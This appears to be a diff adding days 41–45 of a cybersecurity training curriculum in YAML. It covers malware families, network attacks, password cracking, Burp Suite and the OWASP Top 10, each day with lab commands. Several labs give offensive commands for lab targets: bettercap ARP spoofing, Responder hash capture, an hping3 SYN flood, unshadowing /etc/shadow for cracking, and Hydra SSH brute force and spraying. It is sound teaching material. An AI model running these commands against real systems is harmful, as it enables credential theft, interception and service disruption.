@@ -1,0 +1,488 @@
+- day: 41
+  title: Malware Types and How Malware Works
+  hook: Welcome to Phase 4. Before you analyse or detect malware, you need to know the families, how they get in, how they hide and what they want.
+  level: Beginner–Intermediate
+  time: 75 min
+  lab: Linux VM — EICAR test file only
+  goals:
+    - Classify malware — viruses, worms, trojans, ransomware, RATs, stealers, rootkits
+    - Describe the infection lifecycle from delivery to impact
+    - Explain common evasion techniques — packing, obfuscation, fileless execution
+    - Explain the ransomware-as-a-service and infostealer economy
+    - Test detection safely with the EICAR file
+  why:
+    - Ransomware is a business | Ransomware-as-a-service affiliates hit thousands of organisations a year.
+    - Infostealers fuel breaches | Stolen browser credentials and cookies are sold in bulk and lead to major intrusions.
+    - Detection needs understanding | You can’t write good detections for behaviour you don’t understand.
+  concepts:
+    - type: cards
+      eyebrow: Families
+      title: Malware types at a glance
+      cards:
+        - Virus and worm | A virus infects files and needs a user; a worm spreads by itself across networks.
+        - Trojan and loader | Looks legitimate, then downloads the real payload.
+        - Ransomware | Encrypts data and often steals it first — double extortion.
+        - RAT and backdoor | Remote control of the victim’s machine.
+        - Infostealer | Grabs passwords, cookies, crypto wallets and session tokens.
+        - Rootkit and bootkit | Hides deep in the kernel or firmware to stay invisible.
+    - type: steps
+      eyebrow: Lifecycle
+      title: A typical infection lifecycle
+      steps:
+        - Delivery | Phishing, malvertising, cracked software, exposed services
+        - Execution | Macro, script, LNK, ISO, or a user running an EXE
+        - Persistence | Run keys, services, tasks, cron, launch agents
+        - C2 | Beacon to a server for commands
+        - Actions | Steal, spread, encrypt or mine
+    - type: compare
+      eyebrow: Evasion
+      title: How malware hides — and how defenders respond
+      labels: [Evasion trick, Defender counter]
+      left:
+        - Packing and obfuscation change the file’s signature
+        - Fileless execution runs in memory via PowerShell
+        - Living-off-the-land binaries (LOLBins) look legitimate
+        - Sandbox detection — sleeps or checks for VMs
+      right:
+        - Behavioural and memory detection in EDR
+        - Script Block Logging and AMSI
+        - Command-line and parent-child process monitoring
+        - Longer detonation and realistic sandboxes
+    - type: points
+      eyebrow: Economy
+      title: The cybercrime supply chain
+      points:
+        - Initial access brokers sell footholds into companies
+        - Ransomware-as-a-service — developers rent malware to affiliates for a revenue share
+        - Infostealer logs sold on markets and Telegram channels
+        - Bulletproof hosting and crypto payments support it all
+        - Law-enforcement takedowns disrupt groups, but brands often rebrand and return
+      key: Most attacks are run by specialised criminal businesses that buy and sell access. Disrupting any link — credentials, access, payment — breaks the chain.
+  labs:
+    - title: Test detection safely with EICAR
+      goal: EICAR is a harmless standard test string every antivirus flags.
+      code: |
+        sudo apt install -y clamav && sudo freshclam
+        printf 'X5O!P%%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*' > eicar.txt
+        clamscan eicar.txt
+        > eicar.txt: Eicar-Signature FOUND
+        sha256sum eicar.txt
+    - title: Look up a sample’s reputation
+      goal: Use hashes, not files, when researching malware.
+      code: |
+        # Search MalwareBazaar by hash (API key from abuse.ch, free)
+        curl -s -X POST -H "Auth-Key: $ABUSE_KEY" https://mb-api.abuse.ch/api/v1/ -d "query=get_info&hash=<sha256>" | jq '.data[0] | {signature, file_type, tags}'
+        # Recent samples tagged as a stealer family
+        curl -s -X POST -H "Auth-Key: $ABUSE_KEY" https://mb-api.abuse.ch/api/v1/ -d "query=get_taginfo&tag=LummaStealer&limit=5" | jq -r '.data[].sha256_hash'
+  do:
+    - Research malware by hash and reports, not by running it
+    - Keep analysis in isolated VMs with snapshots
+    - Track the families targeting your industry
+    - Back up offline — ransomware targets backups
+  avoid:
+    - Downloading live samples onto your host
+    - Assuming antivirus alone will catch everything
+    - Paying ransoms without legal advice — and without expecting data back
+    - Ignoring infostealer infections on personal devices used for work
+  cheat:
+    - clamscan FILE ~~ Scan a file with ClamAV
+    - sha256sum FILE ~~ Hash for reputation lookups
+    - file FILE ~~ Identify the real file type
+    - MalwareBazaar / VirusTotal ~~ Hash reputation and family tags
+    - "strings -n 8 FILE | less ~~ Quick look for readable text (Day 71)"
+  quiz:
+    - What is the difference between a worm and a virus? | A worm spreads on its own across networks; a virus needs to infect a file and a user to run it.
+    - What is double extortion? | Stealing data before encrypting it, then threatening to leak it if the ransom isn’t paid.
+    - Why do attackers use LOLBins? | Built-in signed tools look legitimate and evade simple allow-lists and antivirus.
+  challenge: Pick a current ransomware or stealer family and write a one-page profile — delivery, persistence, ATT&CK techniques and detections.
+  deliver: The family profile in days/day-041 with links to sources.
+
+- day: 42
+  title: Network Attacks — MITM, Spoofing and DoS
+  hook: On the network, attackers can listen, impersonate and overwhelm. Learn the classic network attacks in your lab — and the detections that catch them.
+  level: Intermediate
+  time: 90 min
+  lab: Kali and Ubuntu on an isolated network
+  goals:
+    - Perform and detect a man-in-the-middle attack in the lab
+    - Explain IP, MAC, DNS and DHCP spoofing
+    - Describe volumetric, protocol and application-layer DoS attacks
+    - Understand SSL stripping and why HSTS stops it
+    - Recommend network-level mitigations
+  why:
+    - Internal attackers are real | Once inside, attackers use LAN attacks to capture credentials and move laterally.
+    - DDoS keeps growing | Record-breaking DDoS attacks now exceed several terabits per second.
+    - Detection opportunities | Network attacks leave clear traces in ARP tables, IDS alerts and flow logs.
+  concepts:
+    - type: cards
+      eyebrow: Interception
+      title: Man-in-the-middle techniques
+      cards:
+        - ARP spoofing | Poison caches so traffic flows through the attacker (Day 20).
+        - Rogue DHCP | Hand out the attacker as gateway or DNS server.
+        - LLMNR and NBT-NS poisoning | Answer Windows name lookups to capture hashes (Responder).
+        - DNS spoofing | Return fake answers to redirect users.
+        - Evil twin Wi-Fi | Fake access point for nearby devices (Day 26).
+        - SSL stripping | Downgrade HTTPS to HTTP when HSTS is missing.
+    - type: table
+      eyebrow: Denial of service
+      title: Types of DoS attack
+      head: [Type, How it works, Mitigation]
+      widths: [2.6, 5.0, 4.53]
+      rows:
+        - Volumetric | Flood bandwidth — UDP and amplification via DNS, NTP, memcached | Upstream scrubbing, CDN, anycast
+        - Protocol | Exhaust state tables — SYN floods | SYN cookies, firewall limits
+        - Application (L7) | Expensive requests — search, login, HTTP/2 rapid reset | WAF, rate limiting, caching
+        - Amplification | Small spoofed request, huge reply to the victim | Block open resolvers, BCP 38 filtering
+    - type: compare
+      eyebrow: Mitigation
+      title: Preventing and detecting network attacks
+      labels: [Prevent, Detect]
+      left:
+        - Dynamic ARP Inspection and DHCP snooping
+        - Disable LLMNR and NBT-NS via Group Policy
+        - HSTS and TLS everywhere, SMB signing
+        - DDoS protection from your cloud or CDN provider
+      right:
+        - Gateway MAC changes and duplicate IPs
+        - IDS alerts for spoofing and floods (Suricata, Day 64)
+        - Spikes in SYNs or half-open connections
+        - NetFlow anomalies — sudden traffic volume shifts
+  labs:
+    - title: ARP man-in-the-middle in the lab
+      goal: Kali intercepts traffic between the Ubuntu victim and its gateway. Lab network only.
+      code: |
+        sudo sysctl -w net.ipv4.ip_forward=1
+        # Bettercap — discover hosts, then spoof the victim
+        sudo bettercap -iface eth0
+        | net.probe on
+        | set arp.spoof.targets 10.10.10.5
+        | arp.spoof on
+        | net.sniff on
+    - title: Capture hashes with Responder
+      goal: Against your Windows lab client — shows why LLMNR must be disabled.
+      code: |
+        sudo responder -I eth0 -dw
+        # On the Windows client, mistype a share name: \\fileservr\docs
+        > [SMB] NTLMv2-SSP Hash : LAB\alice::LAB:1122334455667788:...
+        # Fix — disable LLMNR by GPO, then repeat the test
+    - title: SYN flood and detection
+      goal: Flood your own Ubuntu VM briefly, then see it in the connection table.
+      code: |
+        # From Kali — 10 seconds only, lab target only
+        sudo timeout 10 hping3 -S --flood -p 80 10.10.10.5
+        # On the victim — half-open connections pile up
+        ss -tan state syn-recv | wc -l
+        # SYN cookies are the kernel’s defense
+        sysctl net.ipv4.tcp_syncookies
+  do:
+    - Disable LLMNR, NBT-NS and mDNS where not needed
+    - Enforce SMB signing and HSTS
+    - Use your provider’s DDoS protection
+    - Alert on ARP and gateway anomalies
+  avoid:
+    - Running MITM or flood tools outside your lab
+    - Relying on NAT or firewalls for DDoS protection
+    - Leaving open DNS resolvers on the internet
+    - Plain-text admin protocols on the LAN
+  cheat:
+    - sudo bettercap -iface IF ~~ Interactive MITM framework
+    - sudo responder -I IF ~~ LLMNR and NBT-NS poisoner
+    - sudo hping3 -S --flood -p PORT HOST ~~ SYN flood test (lab only)
+    - ss -tan state syn-recv ~~ Half-open connections
+    - sysctl net.ipv4.tcp_syncookies ~~ SYN cookie protection status
+  quiz:
+    - Why does disabling LLMNR stop Responder attacks? | Windows no longer broadcasts name lookups that Responder can answer.
+    - What makes an amplification attack possible? | UDP services that send large replies to small requests with spoofed source addresses.
+    - How does HSTS stop SSL stripping? | The browser refuses to connect over plain HTTP to a site it knows requires HTTPS.
+  challenge: Run one MITM attack in your lab, then write the Suricata or SIEM detection logic that would have caught it.
+  deliver: Attack evidence and detection logic in days/day-042.
+
+- day: 43
+  title: Password Attacks and Hash Cracking
+  hook: Weak and reused passwords still open doors. Learn how online attacks, password spraying and offline cracking work — so you can measure and fix password risk.
+  level: Intermediate
+  time: 90 min
+  lab: Kali with hashcat and John the Ripper
+  goals:
+    - Compare brute force, dictionary, credential stuffing and password spraying
+    - Identify hash types and crack them with hashcat and John
+    - Use wordlists, rules and masks efficiently
+    - Run online attacks against lab services with Hydra
+    - Detect and prevent password attacks
+  why:
+    - Credentials are the top entry point | Valid accounts are one of the most common ways attackers get in.
+    - GPUs make cracking fast | A modern GPU tries billions of fast hashes per second.
+    - Audit your own risk | Cracking your own AD hashes (with approval) shows exactly how weak passwords are.
+  concepts:
+    - type: table
+      eyebrow: Attack types
+      title: Online and offline password attacks
+      head: [Attack, How it works, Detected by]
+      widths: [2.8, 5.0, 4.33]
+      rows:
+        - Brute force | Every combination against one account | Many failures for one user
+        - Dictionary | Common passwords and wordlists | Failure spikes
+        - Credential stuffing | Leaked username and password pairs from other breaches | Many users, many IPs, few tries each
+        - Password spraying | One common password against many accounts | One password, many users, low and slow
+        - Offline cracking | Guessing against stolen hashes on attacker hardware | Not visible — prevent hash theft instead
+    - type: cards
+      eyebrow: hashcat
+      title: hashcat attack modes
+      cards:
+        - Straight (-a 0) | Wordlist, optionally with rules like best64.
+        - Combination (-a 1) | Joins words from two lists.
+        - Mask (-a 3) | Patterns — ?u?l?l?l?l?d?d matches Summer24.
+        - Hybrid (-a 6 / 7) | Wordlist plus mask, e.g. word then four digits.
+        - Common modes (-m) | 0 MD5, 1000 NTLM, 1800 sha512crypt, 3200 bcrypt, 13100 Kerberoast.
+        - Potfile | Cracked hashes saved — --show displays them.
+    - type: compare
+      eyebrow: Defense
+      title: Making password attacks fail
+      labels: [Prevent, Detect]
+      left:
+        - Phishing-resistant MFA everywhere
+        - Ban breached and common passwords
+        - Long passphrases; slow salted hashes
+        - Smart lockout and rate limiting
+      right:
+        - Many 4625 or failed SSO events across users
+        - Logins from new countries or impossible travel
+        - Successful login after many failures
+        - Honey accounts that should never log in
+  labs:
+    - title: Identify and crack hashes
+      goal: Crack lab hashes with a wordlist and rules.
+      code: |
+        echo -n 'password123' | md5sum | cut -d' ' -f1 > md5.txt
+        hashid -m $(cat md5.txt)
+        gunzip -k /usr/share/wordlists/rockyou.txt.gz
+        hashcat -m 0 -a 0 md5.txt /usr/share/wordlists/rockyou.txt
+        hashcat -m 0 md5.txt --show
+        > 482c811da5d5b4bc6d497ffa98491e38:password123
+    - title: Rules, masks and Linux hashes
+      goal: Crack a sha512crypt hash from a lab shadow file with John and hashcat.
+      code: |
+        sudo unshadow /etc/passwd /etc/shadow > lab-hashes.txt
+        john --wordlist=/usr/share/wordlists/rockyou.txt --rules lab-hashes.txt
+        john --show lab-hashes.txt
+        # hashcat mask — capital, 5 lowercase, 2 digits, symbol
+        hashcat -m 1800 -a 3 hash.txt '?u?l?l?l?l?l?d?d?s'
+    - title: Online attack against a lab service
+      goal: Hydra against Metasploitable’s SSH — then watch it in the victim’s logs.
+      code: |
+        hydra -l msfadmin -P /usr/share/wordlists/fasttrack.txt ssh://10.10.10.5 -t 4
+        > [22][ssh] host: 10.10.10.5   login: msfadmin   password: msfadmin
+        # Password spraying pattern — one password, many users
+        hydra -L users.txt -p 'Winter2027!' ssh://10.10.10.5 -t 1
+  do:
+    - Get written approval before auditing real password hashes
+    - Block breached passwords at creation
+    - Monitor for spraying patterns, not just lockouts
+    - Use MFA so cracked passwords aren’t enough
+  avoid:
+    - Running online attacks against production
+    - Storing cracked passwords insecurely
+    - Complexity rules that produce Password1!
+    - Lockout policies that let attackers lock out everyone
+  cheat:
+    - hashid -m HASH ~~ Identify a hash and its hashcat mode
+    - hashcat -m MODE -a 0 HASHES WORDLIST -r RULES ~~ Wordlist plus rules
+    - hashcat -m MODE -a 3 HASHES MASK ~~ Mask attack
+    - john --wordlist=LIST HASHES ~~ John the Ripper wordlist attack
+    - unshadow passwd shadow > out ~~ Combine Linux files for John
+    - hydra -l USER -P LIST ssh://HOST ~~ Online SSH attack (lab only)
+  quiz:
+    - How does password spraying avoid lockouts? | It tries one or two common passwords across many accounts, staying under per-account lockout limits.
+    - Which hashcat mode is NTLM? | 1000.
+    - Why can’t defenders see offline cracking? | It happens on the attacker’s hardware after hashes are stolen — prevention and MFA matter.
+  challenge: Create 10 lab users with passwords of different styles, dump and crack them, and write which password policies would have stopped each crack.
+  deliver: Results table (no real passwords) and recommendations in days/day-043.
+
+- day: 44
+  title: Web Fundamentals for Security and Burp Suite
+  hook: Burp Suite is the web hacker’s workbench. Today you set it up, intercept traffic and learn to see every request a web app makes — the foundation for the next six days.
+  level: Intermediate
+  time: 120 min
+  lab: Kali, Burp Suite Community, DVWA and Juice Shop
+  goals:
+    - Explain how browsers, web servers, APIs and databases interact
+    - Configure Burp Suite as an intercepting proxy with its CA certificate
+    - Use Proxy, Repeater, Intruder and Decoder
+    - Understand sessions, cookies and same-origin policy
+    - Map an application’s attack surface
+  why:
+    - Every web test starts here | Pentesters and bug bounty hunters live inside an intercepting proxy.
+    - Developers benefit too | Seeing raw requests explains bugs that front-end code hides.
+    - Huge attack surface | Modern apps expose dozens of API endpoints behind one page.
+  concepts:
+    - type: steps
+      eyebrow: Architecture
+      title: What happens when you click Login
+      steps:
+        - Browser | Builds an HTTP request with form data and cookies
+        - Proxy or WAF | May inspect or block it
+        - Web server | Routes to the application code
+        - App logic | Validates input, checks the session
+        - Database | Queries run and results return as HTML or JSON
+    - type: cards
+      eyebrow: Burp Suite
+      title: The Burp tools you’ll use daily
+      cards:
+        - Proxy | Intercept, view and modify every request and response.
+        - HTTP history | Full log of the app’s traffic — your map of the app.
+        - Repeater | Edit and resend one request over and over.
+        - Intruder | Automate payloads across parameters (throttled in Community).
+        - Decoder | Base64, URL, HTML and hex encoding and decoding.
+        - Comparer | Diff two responses to spot subtle changes.
+    - type: compare
+      eyebrow: Browser security
+      title: Same-origin policy and CORS
+      labels: [Same-origin policy, CORS]
+      left:
+        - An origin is scheme + host + port
+        - Scripts can only read responses from their own origin
+        - Stops evil.com reading your bank’s pages
+        - The foundation of browser security
+      right:
+        - Lets servers relax SOP for named origins
+        - Access-Control-Allow-Origin header
+        - Wildcards or reflected origins with credentials are dangerous
+        - Misconfigured CORS leaks private API data
+  labs:
+    - title: Start the targets
+      goal: Run DVWA and Juice Shop locally — bound to 127.0.0.1.
+      code: |
+        docker run -d --name dvwa -p 127.0.0.1:8080:80 vulnerables/web-dvwa
+        docker run -d --name juice -p 127.0.0.1:3000:3000 bkimminich/juice-shop
+        # Burp listens on 127.0.0.1:8080 by default — move it to 8081
+        burpsuite &
+    - title: Proxy your browser through Burp
+      goal: Use Burp’s built-in Chromium, or set FoxyProxy to 127.0.0.1:8081 and install Burp’s CA.
+      code: |
+        # Export Burp’s CA from http://burpsuite and trust it in your lab browser
+        curl -s -x http://127.0.0.1:8081 http://burpsuite/cert -o burp.der
+        openssl x509 -inform der -in burp.der -noout -subject
+        > subject=C = PortSwigger, ... CN = PortSwigger CA
+        # Send test traffic through the proxy
+        curl -s -x http://127.0.0.1:8081 -k https://example.com -o /dev/null -w "%{http_code}\n"
+    - title: Map the attack surface
+      goal: Browse every feature of Juice Shop, then review what Burp recorded.
+      code: |
+        # Hidden paths and API routes from the front-end JavaScript
+        curl -s http://127.0.0.1:3000/main.js | grep -oE '"/(api|rest)/[a-zA-Z/]+' | sort -u | head
+        # Content discovery
+        ffuf -u http://127.0.0.1:3000/FUZZ -w /usr/share/wordlists/dirb/common.txt -mc 200,301,302 -fs 0
+  do:
+    - Explore the whole app before attacking anything
+    - Use Repeater to understand one request deeply
+    - Keep Burp project files as evidence
+    - Use scope settings so you only touch targets you own
+  avoid:
+    - Proxying your personal browsing through Burp
+    - Leaving Burp’s CA trusted in your daily browser
+    - Running Intruder against sites without permission
+    - Testing only through the user interface
+  cheat:
+    - Ctrl+R ~~ Send a request to Repeater
+    - Ctrl+I ~~ Send a request to Intruder
+    - Ctrl+Shift+B ~~ Base64-decode selected text in Burp
+    - curl -x http://127.0.0.1:8081 URL ~~ Route curl through Burp
+    - ffuf -u URL/FUZZ -w LIST ~~ Fast content discovery
+  quiz:
+    - What defines an origin? | The combination of scheme, host and port.
+    - Why install Burp’s CA certificate in the lab browser? | So Burp can decrypt and re-encrypt HTTPS traffic without certificate errors.
+    - What is Repeater used for? | Manually editing and resending a request to test how the server responds.
+  challenge: Map Juice Shop completely — list every API endpoint, parameter and cookie you find, and mark the five most interesting to attack.
+  deliver: An attack-surface map in days/day-044.
+
+- day: 45
+  title: OWASP Top 10 Overview
+  hook: The OWASP Top 10 is the most-cited list of web application risks. Learn what each category means, how it’s exploited and how developers prevent it.
+  level: Intermediate
+  time: 90 min
+  lab: Juice Shop
+  goals:
+    - Name the OWASP Top 10 categories and what changed in the latest edition
+    - Explain each risk with a real-world example
+    - Map categories to the days where you exploit them
+    - Use the Top 10 to structure a web assessment
+    - Know the other OWASP lists — API, LLM and Mobile
+  why:
+    - Universal reference | Compliance standards, contracts and job interviews reference the OWASP Top 10.
+    - Developers know it | It’s the shared vocabulary between security and engineering teams.
+    - Prioritises testing | Covering the Top 10 first catches most serious web bugs.
+  concepts:
+    - type: table
+      eyebrow: The list
+      title: OWASP Top 10 — 2025 edition
+      head: [ID, Category, Example]
+      widths: [1.4, 4.8, 5.93]
+      rows:
+        - A01 | Broken Access Control | Change ?user=12 to ?user=13 and see another account (Day 48)
+        - A02 | Security Misconfiguration | Default credentials, verbose errors, open cloud storage
+        - A03 | Software Supply Chain Failures | Vulnerable or malicious dependencies (Day 84)
+        - A04 | Cryptographic Failures | Unencrypted data, weak hashing
+        - A05 | Injection | SQL injection, XSS and command injection (Days 46, 47, 49)
+        - A06 | Insecure Design | Missing rate limits on password reset
+        - A07 | Authentication Failures | Credential stuffing, weak session handling
+        - A08 | Software or Data Integrity Failures | Unsigned updates, unsafe deserialization
+        - A09 | Logging and Alerting Failures | Attacks go unnoticed
+        - A10 | Mishandling of Exceptional Conditions | Errors that fail open or leak data
+    - type: points
+      eyebrow: What changed
+      title: What’s different from 2021
+      points:
+        - Broken Access Control is still number one
+        - Security Misconfiguration moved up — cloud and container settings matter more
+        - Supply chain failures became a full category, absorbing vulnerable components
+        - SSRF was folded into Broken Access Control
+        - A new category covers mishandled errors and exceptional conditions
+      key: Categories shift between editions, but the habits that prevent them — validate input, check authorisation on every request, keep dependencies patched — stay the same.
+    - type: cards
+      eyebrow: Other OWASP lists
+      title: OWASP lists beyond web apps
+      cards:
+        - API Security Top 10 | BOLA, broken auth, excessive data exposure (Day 50).
+        - Top 10 for LLM Applications | Prompt injection, data leakage, excessive agency (Day 89).
+        - Mobile Top 10 | Insecure storage and communication in apps (Day 92).
+        - ASVS | Application Security Verification Standard — detailed test requirements.
+        - Cheat Sheet Series | Practical secure-coding guidance per topic.
+        - WSTG | Web Security Testing Guide — the tester’s methodology.
+  labs:
+    - title: Tour Juice Shop’s challenges
+      goal: Juice Shop has a hidden scoreboard that maps challenges to OWASP categories.
+      code: |
+        docker start juice 2>/dev/null || docker run -d --name juice -p 127.0.0.1:3000:3000 bkimminich/juice-shop
+        # The scoreboard route is hidden in the front-end code — find it
+        curl -s http://127.0.0.1:3000/main.js | grep -o 'score-board' | head -1
+        # Open http://127.0.0.1:3000/#/score-board and filter by category
+    - title: Quick misconfiguration checks — A02
+      goal: Look for exposed files and verbose errors.
+      code: |
+        for p in .git/config .env robots.txt ftp backup.zip; do
+        | printf "%-14s %s\n" $p $(curl -s -o /dev/null -w "%{http_code}" http://127.0.0.1:3000/$p); done
+        curl -s http://127.0.0.1:3000/ftp/ | head -20
+        # Error handling — does a bad request leak a stack trace?
+        curl -s "http://127.0.0.1:3000/rest/products/search?q='" | head -5
+  do:
+    - Use the Top 10 as a starting checklist, then go deeper with ASVS
+    - Map findings to OWASP categories in reports
+    - Teach developers prevention, not just exploitation
+    - Re-check after each release
+  avoid:
+    - Treating the Top 10 as a complete testing standard
+    - Scanning with a tool and calling it a Top 10 assessment
+    - Ignoring business logic flaws the list can’t cover
+    - Testing apps without permission
+  cheat:
+    - owasp.org/Top10 ~~ The official Top 10
+    - OWASP ASVS ~~ Detailed verification requirements
+    - OWASP WSTG ~~ Testing methodology
+    - Juice Shop /#/score-board ~~ Challenge tracker by category
+  quiz:
+    - Which category has been number one in both recent editions? | Broken Access Control.
+    - Where did SSRF go in the 2025 list? | It was merged into Broken Access Control.
+    - Is the OWASP Top 10 a full testing standard? | No — it’s an awareness list. Use ASVS and WSTG for full testing.
+  challenge: Solve five one-star and two-star Juice Shop challenges and map each to its OWASP category.
+  deliver: A short write-up per challenge in days/day-045.
